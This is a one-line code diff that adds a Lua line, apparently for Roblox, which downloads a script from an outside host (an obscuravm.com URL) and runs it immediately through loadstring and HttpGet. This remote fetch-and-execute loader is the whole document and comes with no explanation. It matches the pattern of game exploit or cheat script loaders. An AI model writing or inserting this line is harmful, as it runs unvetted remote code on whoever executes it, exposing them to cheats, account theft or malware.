@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.obscuravm.com/scripts/7027348094306579815"))()
